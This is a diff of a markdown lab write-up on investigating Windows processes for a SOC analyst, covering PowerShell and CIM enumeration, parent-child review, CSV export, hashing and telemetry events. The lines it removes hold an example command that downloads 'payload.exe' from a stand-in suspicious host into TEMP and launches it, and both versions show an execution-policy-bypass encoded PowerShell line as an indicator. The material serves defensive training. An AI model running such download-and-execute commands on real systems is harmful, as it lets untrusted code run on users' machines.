@@ -2,140 +2,174 @@
 
 ## 1. Objective
 
-Learn how to identify suspicious processes, investigate process relationships and analyse PowerShell execution from a SOC Analyst L1 perspective.
+Practise identifying Windows processes, examining parent-child relationships, reviewing command lines and exporting process inventory for SOC investigation.
 
-## 2. Process Investigation Fundamentals
+## 2. Investigation Scope
 
-A process is a running instance of a program.
+The practical exercise used PowerShell and Windows Management Instrumentation (WMI/CIM) to inspect running processes on a personal Windows endpoint.
 
-Important process attributes:
+Key process attributes:
 
-| Attribute | Description |
+| Attribute | Meaning |
 |---|---|
 | Process Name | Name of the running executable |
-| Process ID (PID) | Unique identifier of a running process |
-| Parent Process ID (PPID) | Identifier of the process that created it |
-| Executable Path | Location of the executable |
-| Command Line | Command and arguments used to launch the process |
-| User Account | Account under which the process runs |
+| PID | Unique process identifier |
+| PPID | Identifier of the parent process |
+| Executable Path | Location of the executable, when available |
+| Command Line | Launch command and arguments |
+| User Context | Account associated with the process, where collected |
 
-## 3. PowerShell Process Investigation
+## 3. Process Inventory
 
-### Scenario
-
-A Windows endpoint generates an alert involving:
+Command:
 
 ```powershell
-powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand <BASE64>
+Get-Process |
+Select-Object ProcessName, Id, CPU |
+Sort-Object ProcessName |
+Format-Table -AutoSize
 ```
 
-### Why investigate?
+This produces an initial inventory of running processes. Process names alone do not prove whether software is benign or malicious.
 
-- ExecutionPolicy Bypass can avoid normal PowerShell execution policy restrictions.
-- EncodedCommand can conceal the command from casual inspection.
-- NoProfile starts PowerShell without loading the user's profile.
+## 4. PowerShell Process Review
 
-These parameters are suspicious in context but do not independently prove malicious activity.
-
-## 4. Identify Running Processes
-
-### List running processes
+Identify PowerShell processes:
 
 ```powershell
-Get-Process
+Get-Process powershell,pwsh -ErrorAction SilentlyContinue |
+Select-Object ProcessName, Id, StartTime
 ```
 
-### Identify PowerShell processes
-
-```powershell
-Get-Process powershell
-```
-
-### Inspect process details
+Collect process IDs, parent process IDs, executable paths and command lines:
 
 ```powershell
 Get-CimInstance Win32_Process |
-Where-Object {$_.Name -eq "powershell.exe"} |
-Select-Object ProcessId, ParentProcessId, CommandLine
+Where-Object {$_.Name -match "powershell|pwsh"} |
+Select-Object ProcessId, ParentProcessId, Name, ExecutablePath, CommandLine |
+Format-List
 ```
 
-Investigate the process ID, parent process, command line and execution context.
+## 5. Parent-Child Process Investigation
 
-## 5. Base64 Command Investigation
+A process should be reviewed in context. Investigate:
+- Parent process and its path.
+- Child process and its command line.
+- User account and execution time.
+- Whether the parent-child relationship is expected for the application.
+- Related network connections and file activity.
 
-### Example encoded command
+Example query for a process and its parent:
+
+```powershell
+$targetPid = 6052
+$proc = Get-CimInstance Win32_Process -Filter "ProcessId = $targetPid"
+$parent = Get-CimInstance Win32_Process -Filter "ProcessId = $($proc.ParentProcessId)"
+
+$proc | Select-Object ProcessId, ParentProcessId, Name, ExecutablePath, CommandLine
+$parent | Select-Object ProcessId, ParentProcessId, Name, ExecutablePath, CommandLine
+```
+
+The PID above is an example from the lab exercise, not a universal value. PIDs change between sessions.
+
+## 6. Command-Line Investigation
+
+Review command-line arguments for indicators requiring context, such as:
+- Encoded commands.
+- Execution policy options.
+- Unexpected script paths.
+- Downloads or execution from temporary directories.
+- Unusual parent-child relationships.
+
+Example:
 
 ```text
-V3JpdGUtT3V0cHV0ICJTb2MgQW5hbHlzdCBUZXN0Ig==
+powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand <BASE64>
 ```
 
-### Decode using PowerShell
+These switches may warrant investigation but do not independently prove malicious activity. Base64 is encoding, not encryption. Decode suspicious content for inspection without executing unknown commands.
+
+## 7. Process Inventory Export
+
+The process inventory was exported to the user's Desktop using the actual OneDrive-backed Desktop path:
 
 ```powershell
-$encoded = "V3JpdGUtT3V0cHV0ICJTb2MgQW5hbHlzdCBUZXN0Ig=="
+$desktop = [Environment]::GetFolderPath("Desktop")
 
-[System.Text.Encoding]::Unicode.GetString(
-    [System.Convert]::FromBase64String($encoded)
-)
+Get-CimInstance Win32_Process |
+Select-Object ProcessId, ParentProcessId, Name, ExecutablePath, CommandLine |
+Export-Csv "$desktop\Process-Investigation.csv" -NoTypeInformation
+
+Test-Path "$desktop\Process-Investigation.csv"
 ```
 
-### Expected output
+The export was verified with `Test-Path`, which returned `True`.
+
+The CSV is a local working artifact. The screenshot documents successful export and verification; it does not mean the CSV itself has been committed to this repository.
+
+## 8. Suspicious Executable Investigation Concepts
+
+For an executable requiring further review:
+- Record its path and SHA256 hash.
+- Inspect its Authenticode signature.
+- Review publisher and certificate status.
+- Correlate process creation with network connections and DNS activity.
+- Check approved threat intelligence sources.
+- Preserve evidence and escalate when justified.
+
+Commands:
 
 ```powershell
-Write-Output "Soc Analyst Test"
+Get-FileHash "C:\Path\sample.exe" -Algorithm SHA256
+Get-AuthenticodeSignature "C:\Path\sample.exe"
 ```
 
-Base64 is an encoding format, not encryption. Decode suspicious commands for inspection without executing them.
+Do not execute unknown files on a production endpoint. Use an isolated analysis environment where appropriate.
 
-## 6. Suspicious Executable Download Investigation
+## 9. Relevant Telemetry
 
-### Example command
-
-```powershell
-Invoke-WebRequest -Uri "http://suspicious-example.com/payload.exe" -OutFile "$env:TEMP\update.exe"
-
-Start-Process "$env:TEMP\update.exe"
-```
-
-### Investigation
-
-- Identify the download URL.
-- Determine the destination file path.
-- Identify the process responsible for the download.
-- Check whether the executable was launched.
-- Investigate process ancestry and user context.
-- Examine network activity.
-
-A downloaded executable in the TEMP directory is not automatically malicious, but it warrants investigation.
-
-## 7. File Integrity and Digital Signature Verification
-
-### Calculate SHA256
-
-```powershell
-Get-FileHash "C:\Path\update.exe" -Algorithm SHA256
-```
-
-### Verify digital signature
-
-```powershell
-Get-AuthenticodeSignature "C:\Path\update.exe"
-```
-
-Investigate:
-- File hash.
-- Publisher.
-- Signature status.
-- Certificate validity.
-- Threat intelligence reputation.
-
-Unknown executables should be analysed in an isolated environment.
-
-## 8. Relevant Windows and Sysmon Events
-
-| Event ID | Source | Investigation purpose |
+| Event ID | Source | Use |
 |---|---|---|
-| 4688 | Windows Security | Process creation |
-| 4104 | PowerShell Operational | Script block logging |
+| 4688 | Windows Security | Process creation, when auditing is enabled |
+| 4104 | PowerShell Operational | Script block logging, when enabled |
 | 1 | Sysmon | Process creation |
-| 3 | Sys
+| 3 | Sysmon | Network connection |
+| 22 | Sysmon | DNS query |
+
+Event availability depends on audit policy, PowerShell logging and Sysmon configuration.
+
+## 10. Evidence
+
+The existing evidence folder contains:
+
+- `01-Windows-Running-Processes.png`
+- `02-Process-Parent-Child-Analysis.png`
+- `03-PowerShell-Command-Line-Investigation.png`
+- `04-Process-Investigation-CSV-Export-Verification.png`
+
+## 11. SOC Analyst Workflow
+
+1. Identify the process and its PID.
+2. Record path, command line and user context.
+3. Examine the parent process and child activity.
+4. Assess whether the execution pattern is expected.
+5. Correlate process activity with Windows, PowerShell and Sysmon events.
+6. Investigate associated files, DNS and network connections.
+7. Preserve relevant evidence.
+8. Document findings and escalate suspected malicious activity through the approved process.
+
+## 12. Lab Status and Limitations
+
+**Status:** Practical process inventory, process relationship review, command-line inspection and CSV export evidence have been collected. Final investigation interpretation and additional telemetry correlation remain in progress.
+
+No malware execution or endpoint compromise is claimed by this lab. Example command lines are educational indicators, not evidence of an actual incident.
+
+## 13. Skills Practised
+
+- Windows process enumeration
+- PID and PPID analysis
+- Parent-child process investigation
+- PowerShell command-line review
+- CSV evidence export
+- File hash and digital signature verification concepts
+- Endpoint investigation documentation
